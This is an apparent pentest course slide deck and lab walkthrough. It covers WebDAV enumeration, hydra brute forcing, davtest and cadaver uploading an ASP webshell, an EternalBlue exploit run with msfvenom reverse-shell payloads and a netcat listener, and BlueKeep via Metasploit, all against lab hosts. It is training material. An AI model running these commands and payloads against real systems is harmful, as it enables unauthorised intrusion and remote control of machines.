+|   NetBIOS_Computer_Name: DOTNETGOAT
+|   DNS_Domain_Name: DotNetGoat
+|   DNS_Computer_Name: DotNetGoat
+|   Product_Version: 10.0.17763
+
+
+[2] NMAP SCAN CONTINUED (RDP AND SMB SCRIPT OUTPUT)
+
+[screenshot repeats the last lines of the previous screenshot, then continues]
+
+|   Server Date: Fri, 24 Dec 2021 01:12:51 GMT
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+3306/tcp open  mysql         MySQL (unauthorized)
+3389/tcp open  ms-wbt-server Microsoft Terminal Services
+| rdp-ntlm-info:
+|   Target_Name: DOTNETGOAT
+|   NetBIOS_Domain_Name: DOTNETGOAT
+|   NetBIOS_Computer_Name: DOTNETGOAT
+|   DNS_Domain_Name: DotNetGoat
+|   DNS_Computer_Name: DotNetGoat
+|   Product_Version: 10.0.17763
+|   System_Time: 2021-12-24T01:12:51+00:00
+| ssl-cert: Subject: commonName=DotNetGoat
+|   Not valid before: 2021-12-23T01:10:01
+|   Not valid after: 2022-06-24T01:10:01
+|_ssl-date: 2021-12-24T01:13:00+00:00; 0s from scanner time.
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb2-security-mode:
+|   2.02:
+|_    Message signing enabled but not required
+| smb2-time:
+|   date: 2021-12-24T01:12:53
+|_  start_date: N/A
+
+
+PAGE 16
+======
+
+[1] NMAP OUTPUT — WEBDAV SCRIPT SECTION (cropped view of the same scan)
+
+PORT     STATE SERVICE       VERSION
+80/tcp   open  http          Microsoft IIS httpd 10.0
+| http-methods:
+|   Potentially risky methods: TRACE COPY PROPFIND LOCK UNLOCK PROPPATCH MKCOL PUT DELETE MOVE
+|_http-server-header: Microsoft-IIS/10.0
+|_http-title: Did not follow redirect to /Default.aspx
+| http-webdav-scan:
+|   Server Type: Microsoft-IIS/10.0
+|   WebDAV type: Unknown
+|   Allowed Methods: OPTIONS, TRACE, GET, HEAD, POST, COPY, PROPFIND, LOCK, UNLOCK
+|   Public Options: OPTIONS, TRACE, GET, HEAD, POST, PROPFIND, PROPPATCH, MKCOL, PUT, DELETE, COPY,
+    LOCK, UNLOCK
+|   Server Date: Fri, 24 Dec 2021 01:12:51 GMT
+135/tcp  open  msrpc         Microsoft Windows RPC
+139/tcp  open  netbios-ssn   Microsoft Windows netbios-ssn
+445/tcp  open  microsoft-ds?
+
+
+[2] HTTP-ENUM SCAN TO DISCOVER THE WEBDAV FOLDER
+
+root@attackdefense:~# nmap -sV -p 80 --script=http-enum 10.2.17.124
+Starting Nmap 7.91 ( https://nmap.org ) at 2021-12-24 06:44 IST
+Nmap scan report for 10.2.17.124
+Host is up (0.0032s latency).
+PORT   STATE SERVICE VERSION
+80/tcp open  http    Microsoft IIS httpd 10.0
+| http-enum:
+|_  /webdav/: Potentially interesting folder (401 Unauthorized)
+|_http-server-header: Microsoft-IIS/10.0
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 19.34 seconds
+root@attackdefense:~#
+
+
+PAGE 17
+======
+
+[1] WEBGOAT.NET WEB APPLICATION AND IIS BASIC AUTH PROMPT
+
+WebGoat.NET
+
+Welcome to WebGoat.NET
+Rebuild Database | Login
+
+Getting Started with WebGoat.NET
+  Welcome
+  Web Proxy Test
+  WebGoat Coins Customer Portal
+  Cross Site Scri[pting]            (label cut off by the login popup)
+  Authentication
+  Testing and De[sign]              (label cut off by the login popup)
+  Encryption
+  .NET Exploits
+
+WELCOME TO WEBGOAT.NET
+
+WebGoat.NET is a purposefully insecure web application - use it to learn and
+understand about bad coding practices in .NET. Each Module on the left side
+illustrates a common web vulnerability. WebGoat.NET was designed to be used in
+live training and/or e-learning environments.
+
+Authentication Required
+  http://10.2.17.124 is requesting your username and password. The site says:
+  "10.2.17.124"
+  Username:
+  Password:
+  [Cancel]  [OK]
+
+
+[2] HYDRA HTTP-GET BRUTE FORCE AGAINST /webdav/
+
+root@attackdefense:~# hydra -L /usr/share/wordlists/metasploit/common_users.txt -P /usr/share/wordlists/metasploit/common_passwords.txt 10.2.17.124 http-get /webdav/
+Hydra v9.1 (c) 2020 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2021-12-24 06:48:57
+[DATA] max 16 tasks per 1 server, overall 16 tasks, 400 login tries (1:8/p:50), ~25 tries per task
+[DATA] attacking http-get://10.2.17.124:80/webdav/
+
+
+PAGE 18
+======
+
+[1] WEBDAV DIRECTORY LISTING IN THE BROWSER
+
+10.2.17.124 - /webdav/
+
+[To Parent Directory]
+
+1/2/2021  12:53 PM    13  AttackDefense.txt
+1/2/2021  12:53 PM   168  web.config
+
+
+[2] DAVTEST — CONNECTION TEST WITHOUT AND WITH CREDENTIALS
+
+root@attackdefense:~# davtest -url http://10.2.17.124/webdav
+********************************************************
+Testing DAV connection
+OPEN FAIL: http://10.2.17.124/webdav Unauthorized. Basic realm="10.2.17.124"
+root@attackdefense:~# davtest -auth bob:password_123321 -url http://10.2.17.124/webdav
+
+
+[3] DAVTEST — UPLOAD AND EXECUTION RESULTS
+
+PUT aspx SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.aspx
+PUT asp SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.asp
+PUT pl SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.pl
+PUT jhtml SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.jhtml
+PUT cgi SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.cgi
+PUT cfm SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.cfm
+PUT html SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.html
+PUT shtml SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.shtml
+PUT php SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.php
+********************************************************
+Checking for test file execution
+EXEC txt SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.txt
+EXEC jsp FAIL
+EXEC aspx FAIL
+EXEC asp SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.asp
+EXEC pl FAIL
+EXEC jhtml FAIL
+EXEC cgi FAIL
+EXEC cfm FAIL
+EXEC html SUCCEED: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.html
+EXEC shtml FAIL
+EXEC php FAIL
+********************************************************
+/usr/bin/davtest Summary:
+Created: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz
+PUT File: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.txt
+PUT File: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.jsp
+PUT File: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.aspx
+PUT File: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.asp
+PUT File: http://10.2.17.124/webdav/DavTestDir_U3tigmD3SFfZz/davtest_U3tigmD3SFfZz.pl
+
+
+PAGE 19
+======
+
+[1] CADAVER — HELP, AUTHENTICATION, LISTING AND UPLOADING THE ASP WEBSHELL
+
+root@attackdefense:~# cadaver
+Terminated by signal 2.
+root@attackdefense:~# cadaver --help
+Usage: cadaver [OPTIONS] http://hostname[:port]/path
+Port defaults to 80, path defaults to '/'
+Options:
+ -t, --tolerant            Allow cd/open into non-WebDAV enabled collection.
+ -r, --rcfile=FILE         Read script from FILE instead of ~/.cadaverrc.
+ -p, --proxy=PROXY[:PORT]  Use proxy host PROXY and optional proxy port PORT.
+ -V, --version             Display version information.
+ -h, --help                Display this help message.
+Please send bug reports and feature requests to <cadaver@webdav.org>
+root@attackdefense:~# cadaver http://10.2.17.124/webdav
+Authentication required for 10.2.17.124 on server '10.2.17.124':
+Username: bob
+Password:
+dav:/webdav/> ls
+Listing collection '/webdav/': succeeded.
+Coll: DavTestDir_U3tigmD3SFfZz                0  Dec 24 06:52
+AttackDefense.txt                           13  Jan  2  2021
+web.config                                 168  Jan  2  2021
+dav:/webdav/> put /usr/share/webshells/asp/webshell.asp
+Uploading /usr/share/webshells/asp/webshell.asp to `/webdav/webshell.asp':
+Progress: [=============================>] 100.0% of 1362 bytes succeeded.
+dav:/webdav/> 
+
+
+[2] THE UPLOADED ASP WEBSHELL RUNNING IN THE BROWSER
+
+10.2.17.124/webdav/webshell.asp?cmd=type+C%3A\flag.b[ rest of the URL cut off at the right edge ]
+
+  [Run]
+
+  \\DOTNETGOAT\bob 10.2.17.124
+  The server's port:
+  80
+  The server's software:
+  Microsoft-IIS/10.0
+  The server's local address:
+  10.2.17.124
+
+  0cc175b9c0f1b6a831c399e269772661
+
+
+PAGE 20
+======
+
+[1] LAB WALKTHROUGH — STEPS 3 AND 4
+
+Step 3: We have discovered that multiple ports are open. We will be focusing on
+port 80 where the IIS server is running.
+
+Running http-enum nmap script to discover interesting directories.
+
+Command:
+nmap --script http-enum -sV -p 80 demo.ine.local
+
+  nmap --script http-enum -sV -p 80 demo.ine.local
+  Starting Nmap 7.94SVN ( https://nmap.org ) at 2024-07-10 09:37 IST
+  Nmap scan report for demo.ine.local (10.0.31.40)
+  Host is up (0.0026s latency).
+  PORT   STATE SERVICE VERSION
+  80/tcp open  http    Microsoft IIS httpd 10.0
+  | http-enum:
+  |_  /webdav/: Potentially interesting folder (401 Unauthorized)
+  |_http-server-header: Microsoft-IIS/10.0
+  Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+  Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+  Nmap done: 1 IP address (1 host up) scanned in 24.57 seconds
+
+We have found the webdav directory also received 401 error i.e Unauthorized.
+
+Step 4: Running davtest tool.
+
+Command:
+davtest -url http://demo.ine.local/webdav
+
+
+PAGE 21
+======
+
+[1] DAVTEST WITH VALID CREDENTIALS AGAINST demo.ine.local
+
+  davtest -auth bob:password_123321 -url http://demo.ine.local/webdav
+***************************************************************
+Testing DAV connection
+OPEN SUCCEED: http://demo.ine.local/webdav
+***************************************************************
+NOTE Random string for this session: AqOe5dckMtF
+***************************************************************
+Creating directory
+MKCOL SUCCEED: Created http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF
+***************************************************************
+Sending test files
+PUT txt SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.txt
+PUT pl SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.pl
+PUT html SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.html
+PUT jsp SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.jsp
+PUT php SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.php
+PUT cgi SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.cgi
+PUT jhtml SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.jhtml
+PUT shtml SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.shtml
+PUT cfm SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.cfm
+PUT asp SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.asp
+PUT aspx SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.aspx
+***************************************************************
+Checking for test file execution
+EXEC txt SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.txt
+EXEC txt FAIL
+EXEC pl FAIL
+EXEC html SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.html
+EXEC html FAIL
+EXEC jsp FAIL
+EXEC php FAIL
+EXEC cgi FAIL
+EXEC pl FAIL
+EXEC html SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.html
+EXEC html FAIL
+EXEC jsp FAIL
+EXEC php FAIL
+EXEC cgi FAIL
+EXEC jhtml FAIL
+EXEC shtml FAIL
+EXEC cfm FAIL
+EXEC asp SUCCEED: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.asp
+EXEC asp FAIL
+EXEC aspx FAIL
+***************************************************************
+/usr/bin/davtest Summary:
+Created: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.txt
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.pl
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.html
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.jsp
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.php
+PUT File: http://demo.ine.local/webdav/DavTestDir_AqOe5dckMtF/davtest_AqOe5dckMtF.cgi
+
+
+PAGE 22
+======
+
+[1] LAB WALKTHROUGH — STEPS 5 AND 6 (UPLOADING A BACKDOOR WITH CADAVER)
+
+Step 5: Upload a .asp backdoor on the target machine to /webdav directory using
+cadaver utility.
+
+The .asp backdoor present in "/usr/share/webshells/asp/" directory. i.e
+/usr/share/webshells/asp/webshell.asp
+
+Command:
+cadaver http://demo.ine.local/webdav
+
+Enter credentials: bob:password_123321
+
+  cadaver http://demo.ine.local/webdav
+  Authentication required for demo.ine.local on server 'demo.ine.local':
+  Username: bob
+  Password:
+  dav:/webdav/> ls
+  Listing collection '/webdav/': succeeded.
+  Coll: DavTestDir_AqOe5dckMtF                     0  Jul 10 09:39
+  AttackDefense.txt                               13  Jan  2  2021
+  web.config                                     168  Jan  2  2021
+  dav:/webdav/> 
+
+We can interact with the webdav directory using the cadaver tool.
+
+Step 6: Uploading asp backdoor to the IIS web server in webdav directory.
+
+Commands:
+put /usr/share/webshells/asp/webshell.asp
+ls
+
+
+PAGE 23
+======
+
+[1] LAB WALKTHROUGH — STEP 7 (ACCESSING THE BACKDOOR)
+
+Step 7: Access the backdoor using the firefox browser.
+
+URL: http://demo.ine.local/webdav
+
+Enter credentials: bob:password_123321
+
+  demo.ine.local
+  This site is asking you to sign in.
+  Username   bob
+  Password
+
+We can enter Windows commands in the text-box input field.
+
+http://demo.ine.local/webdav/webshell.asp
+
+  demo.ine.local/webdav/web[shell.asp]
+  [Run]
+
+  \\DOTNETGOAT\bob demo.ine.local
+  The server's port:
+  80
+  The server's software:
+  Microsoft-IIS/10.0
+
+
+PAGE 24
+======
+
+[1] MS17-010 ETERNALBLUE EXPLOIT
+
+MS17-010 EternalBlue Exploit
+
+EternalBlue (MS17-010/CVE-2017-0144) is the name given to a collection of
+Windows vulnerabilities and exploits that allow attackers to remotely execute
+arbitrary code and gain access to a Windows system and consequently the network
+that the target system is a part of.
+
+The EternalBlue exploit was developed by the NSA (National Security Agency) to
+take advantage of the MS17-010 vulnerability and was leaked to the public by a
+hacker group called the Shadow Brokers in 2017.
+
+The EternalBlue exploit takes advantage of a vulnerability in the Windows SMBv1
+protocol that allows attackers to send specially crafted packets that
+consequently facilitate the execution of arbitrary commands.
+
+
+[2] MS17-010 ETERNALBLUE EXPLOIT — AFFECTED VERSIONS
+
+MS17-010 EternalBlue Exploit
+
+The EternalBlue exploit was used in the WannaCry ransomware attack on June 27,
+2017 to exploit other Windows systems across networks with the objective of
+spreading the ransomware to as many systems as possible.
+
+This vulnerability affects multiple versions of Windows:
+
+  Windows Vista
+  Windows 7
+  Windows Server 2008
+  Windows 8.1
+  Windows Server 2012
+  Windows 10
+  Windows Server 2016
+
+
+PAGE 25
+======
+
+[1] MS17-010 ETERNALBLUE EXPLOIT — PATCHING AND MODULES
+
+MS17-010 EternalBlue Exploit
+
+Microsoft released a patch for the vulnerability in March, 2017, however, many
+users and companies have still not yet patched their systems.
+
+The EternalBlue exploit has a MSF auxiliary module that can be used to check if
+a target system if vulnerable to the exploit and also has an exploit module that
+can be used to exploit the vulnerability on unpatched systems.
+
+The EternalBlue exploit module can be used to exploit vulnerable Windows systems
+and consequently provide us with a privileged meterpreter session on the target
+system.
+
+In addition to MSF modules, we can also manually exploit the vulnerability by
+utilizing publicly available exploit code.
+
+
+[2] TOOLS & ENVIRONMENT
+
+Tools & Environment
+
+AutoBlue-MS17-010: https://github.com/3ndG4me/AutoBlue-MS17-010
+
+Target system: Windows Server 2008 R2
+
+Penetration Testing distribution: Kali Linux
+
+
+PAGE 26
+======
+
+[1] MANUAL MS17-010 EXPLOIT — NMAP SERVICE/OS SCAN OF THE TARGET
+
+>$ sudo nmap -sV -p 445 -O 10.10.10.12
+[sudo] password for kali:
+Starting Nmap 7.92 ( https://nmap.org ) at 2021-12-24 19:05 EST
+Nmap scan report for 10.10.10.12
+Host is up (0.00037s latency).
+PORT    STATE SERVICE      VERSION
+445/tcp open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+MAC Address: 08:00:27:CE:9D:1A (Oracle VirtualBox virtual NIC)
+Warning: OSScan results may be unreliable because we could not find at least 1 open and 1 closed port
+Device type: general purpose
+Running: Microsoft Windows 7|2008|8.1
+OS CPE: cpe:/o:microsoft:windows_7::- cpe:/o:microsoft:windows_7::sp1 cpe:/o:microsoft:windows_server_2008::sp1 cpe:/o:microsoft:windows_server_2008:r2 cpe:/o:microsoft:windows_8 cpe:/o:microsoft:windows_8.1
+OS details: Microsoft Windows 7 SP0 - SP1, Windows Server 2008 SP1, Windows Server 2008 R2, Windows 8, or Windows 8.1 Update 1
+Network Distance: 1 hop
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+OS and Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 8.24 seconds
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$
+
+
+[2] NMAP smb-vuln-ms17-010 SCRIPT CONFIRMS THE VULNERABILITY
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+Starting Nmap 7.92 ( https://nmap.org ) at 2021-12-24 19:06 EST
+Nmap scan report for 10.10.10.12
+Host is up (0.00031s latency).
+PORT    STATE SERVICE      VERSION
+445/tcp open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds
+MAC Address: 08:00:27:CE:9D:1A (Oracle VirtualBox virtual NIC)
+Service Info: OS: Windows Server 2008 R2 - 2012; CPE: cpe:/o:microsoft:windows
+
+Host script results:
+| smb-vuln-ms17-010:
+|   VULNERABLE:
+|   Remote Code Execution vulnerability in Microsoft SMBv1 servers (ms17-010)
+|     State: VULNERABLE
+|     IDs:  CVE:CVE-2017-0143
+|     Risk factor: HIGH
+|       A critical remote code execution vulnerability exists in Microsoft SMBv1
+|       servers (ms17-010).
+|
+|     Disclosure date: 2017-03-14
+|     References:
+|       https://technet.microsoft.com/en-us/library/security/ms17-010.aspx
+|       https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2017-0143
+|_      https://blogs.technet.microsoft.com/msrc/2017/05/12/customer-guidance-for-wannacrypt-attacks/
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 6.83 seconds
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$
+
+
+PAGE 27
+======
+
+[1] LISTING THE AUTOBlue-MS17-010 REPOSITORY
+
+>$ ls -al
+total 200
+drwxr-xr-x  4 kali kali   4096 Dec 24 18:51 .
+drwxr-xr-x  3 kali kali   4096 Dec 24 18:51 ..
+-rw-r--r--  1 kali kali  26444 Dec 24 18:51 eternalblue_exploit10.py
+-rw-r--r--  1 kali kali  25741 Dec 24 18:51 eternalblue_exploit7.py
+-rw-r--r--  1 kali kali  24106 Dec 24 18:51 eternalblue_exploit8.py
+-rw-r--r--  1 kali kali   2801 Dec 24 18:51 eternal_checker.py
+drwxr-xr-x  8 kali kali   4096 Dec 24 19:08 .git
+-rw-r--r--  1 kali kali   1070 Dec 24 18:51 LICENSE
+-rwxr-xr-x  1 kali kali   3853 Dec 24 18:51 listener_prep.sh
+-rw-r--r--  1 kali kali  25725 Dec 24 18:51 mysmb.py
+-rw-r--r--  1 kali kali   5352 Dec 24 18:51 README.md
+-rw-r--r--  1 kali kali      8 Dec 24 18:51 requirements.txt
+drwxr-xr-x  2 kali kali   4096 Dec 24 18:51 shellcode
+-rw-r--r--  1 kali kali  49249 Dec 24 18:51 zzz_exploit.py
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$
+
+
+[2] GENERATING THE SHELLCODE WITH shell_prep.sh
+
+>$ ./shell_prep.sh
+
+  Eternal Blue Windows Shellcode Compiler
+
+  Let's compile them windoos shellcodezzz
+
+Compiling x64 kernel shellcode
+Compiling x86 kernel shellcode
+kernel shellcode compiled, would you like to auto generate a reverse shell with msfvenom? (Y/n)
+y
+LHOST for reverse connection:
+10.10.10.10
+LPORT you want x64 to listen on:
+1234
+LPORT you want x86 to listen on:
+1234
+Type 0 to generate a meterpreter shell or 1 to generate a regular cmd shell
+1
+Type 0 to generate a staged payload or 1 to generate a stageless payload
+1
+Generating x64 cmd shell (stageless)...
+msfvenom -p windows/x64/shell_reverse_tcp -f raw -o sc_x64_msf.bin EXITFUNC=thread LHOST=10.10.10.10 LPORT=1234
+
+
+PAGE 28
+======
+
+[1] MSFVENOM PAYLOAD GENERATION FOR BOTH ARCHITECTURES
+
+msfvenom -p windows/x64/shell_reverse_tcp -f raw -o sc_x64_msf.bin EXITFUNC=thread LHOST=10.10.10.10 LPORT=1234
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x64 from the payload
+No encoder specified, outputting raw payload
+Payload size: 460 bytes
+Saved as: sc_x64_msf.bin
+Generating x86 cmd shell (stageless)...
+msfvenom -p windows/shell_reverse_tcp -f raw -o sc_x86_msf.bin EXITFUNC=thread LHOST=10.10.10.10 LPORT=1234
+[-] No platform was selected, choosing Msf::Module::Platform::Windows from the payload
+[-] No arch selected, selecting arch: x86 from the payload
+No encoder specified, outputting raw payload
+Payload size: 324 bytes
+Saved as: sc_x86_msf.bin
+MERGING SHELLCODE Woooo!!!
+DONE
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010/shellcode
+>$
+
+
+[2] STARTING THE NETCAT LISTENER
+
+>$ nc -nvlp 1234
+listening on [any] 1234 ...
+
+
+[3] SHELLCODE DIRECTORY LISTING, cd .. AND chmod ON THE EXPLOIT
+
+>$ ls -al
+total 88
+drwxr-xr-x  2 kali kali  4096 Dec 24 19:12 .
+drwxr-xr-x  4 kali kali  4096 Dec 24 18:51 ..
+-rw-r--r--  1 kali kali 20305 Dec 24 18:51 eternalblue_kshellcode_x64.asm
+-rw-r--r--  1 kali kali 19862 Dec 24 18:51 eternalblue_kshellcode_x86.asm
+-rw-r--r--  1 kali kali  1598 Dec 24 18:51 eternalblue_sc_merge.py
+-rw-r--r--  1 kali kali  2205 Dec 24 19:12 sc_all.bin
+-rw-r--r--  1 kali kali  1232 Dec 24 19:12 sc_x64.bin
+-rw-r--r--  1 kali kali   772 Dec 24 19:10 sc_x64_kernel.bin
+-rw-r--r--  1 kali kali   460 Dec 24 19:12 sc_x64_msf.bin
+-rw-r--r--  1 kali kali   962 Dec 24 19:12 sc_x86.bin
+-rw-r--r--  1 kali kali   638 Dec 24 19:10 sc_x86_kernel.bin
+-rw-r--r--  1 kali kali   324 Dec 24 19:12 sc_x86_msf.bin
+-rwxr-xr-x  1 kali kali  4557 Dec 24 18:51 shell_prep.sh
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010/shellcode
+>$ cd ..
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$ ls
+eternalblue_exploit10.py  eternalblue_exploit8.py  LICENSE         mysmb.py    requirements.txt  zzz_exploit.py
+eternalblue_exploit7.py   eternal_checker.py       listener_prep.sh  README.md  shellcode
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$ chmod +x eternalblue_exploit7.py
+
+
+PAGE 29
+======
+
+[1] RUNNING THE ETERNALBLUE EXPLOIT SCRIPT
+
+kali@kali:~/Desktop/EternalBlue/AutoBlue-MS17-010
+>$ python eternalblue_exploit7.py 10.10.10.12 shellcode/sc_x64.bin
+shellcode size: 1232
+numGroomConn: 13
+Target OS: Windows Server 2008 R2 Standard 7601 Service Pack 1
+SMB1 session setup allocate nonpaged pool success
+SMB1 session setup allocate nonpaged pool success
+good response status: INVALID_PARAMETER
+done
+
+
+[2] REVERSE SHELL RECEIVED ON THE LISTENER
+
+>$ nc -nvlp 1234
+listening on [any] 1234 ...
+connect to [10.10.10.10] from (UNKNOWN) [10.10.10.12] 49673
+Microsoft Windows [Version 6.1.7601]
+Copyright (c) 2009 Microsoft Corporation. All rights reserved.
+
+C:\Windows\system32>
+
+
+[3] CVE-2019-0708 - BLUEKEEP
+
+CVE-2019-0708 - BlueKeep
+
+BlueKeep (CVE-2019-0708) is the name given to an RDP vulnerability in Windows
+that could potentially allow attackers to remotely execute arbitrary code and
+gain access to a Windows system and consequently the network that the target
+system is a part of.
+
+  • The BlueKeep vulnerability was made public by Microsoft in May 2019.
+
+  • The BlueKeep exploit takes advantage of a vulnerability in the Windows RDP
+    protocol that allows attackers to gain access to a chunk of kernel memory
+    consequently allowing them to remotely execute arbitrary code at the system
+    level without authentication.
+
+
+PAGE 30
+======
+
+[1] CVE-2019-0708 - BLUEKEEP (PATCH AND AFFECTED VERSIONS)
+
+CVE-2019-0708 - BlueKeep
+
+Microsoft released a patch for this vulnerability on May 14th, 2019 and has
+urged companies to patch this vulnerability as soon as possible.
+
+  • At the time of discovery, about 1 million systems worldwide were found to be
+    vulnerable.
+
+The BlueKeep vulnerability affects multiple versions of Windows:
+
+  XP
+  Vista
+  Windows 7
+  Windows Server 2008 & R2
+
+
+[2] CVE-2019-0708 - BLUEKEEP EXPLOIT
+
+CVE-2019-0708 - BlueKeep Exploit
+
+The BlueKeep vulnerability has various illegitimate PoC's and exploit code that
+could be malicious in nature. It is therefore recommended to only utilize
+verified exploit code and modules for exploitation.
+
+  • The BlueKeep exploit has an MSF auxiliary module that can be used to check if
+    a target system if vulnerable to the exploit and also has an exploit module
+    that can be used to exploit the vulnerability on unpatched systems.
+
+  • The BlueKeep exploit module can be used to exploit vulnerable Windows systems
+    and consequently provide us with a privileged meterpreter session on the
+    target system.
+
+Note: Targeting Kernel space memory and applications can cause system crashes.
+
+
+PAGE 31
+======
+
+[1] BLUEKEEP — PORT SCAN AND LAUNCHING MSFCONSOLE
+
+>$ sudo nmap -p 3389 10.10.10.7
+Starting Nmap 7.92 ( https://nmap.org ) at 2021-12-26 17:22 EST
+Nmap scan report for 10.10.10.7
+Host is up (0.00035s latency).
+PORT     STATE SERVICE
+3389/tcp open  ms-wbt-server
+MAC Address: 08:00:27:D9:DC:50 (Oracle VirtualBox virtual NIC)
+Nmap done: 1 IP address (1 host up) scanned in 0.28 seconds
+kali@kali
+>$ msfconsole
+
+
+[2] BLUEKEEP MODULE — TARGETS, TARGET SELECTION AND EXPLOIT START
+
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > show targets
+
+Exploit targets:
+
+Id  Name
+--  ----
+0   Automatic targeting via fingerprinting
+1   Windows 7 SP1 / 2008 R2 (6.1.7601 x64)
+2   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - Virtualbox 6)
+3   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 14)
+4   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 15)
+5   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - VMWare 15.1)
+6   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - Hyper-V)
+7   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - AWS)
+8   Windows 7 SP1 / 2008 R2 (6.1.7601 x64 - QEMU/KVM)
+
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > set target 2
+target => 2
+msf6 exploit(windows/rdp/cve_2019_0708_bluekeep_rce) > exploit
+
+[*] Started reverse TCP handler on 10.10.10.10:4444
+[*] 10.10.10.7:3389 - Running automatic check ("set AutoCheck false" to disable)
+[*] 10.10.10.7:3389 - Using auxiliary/scanner/rdp/cve_2019_0708_bluekeep as check
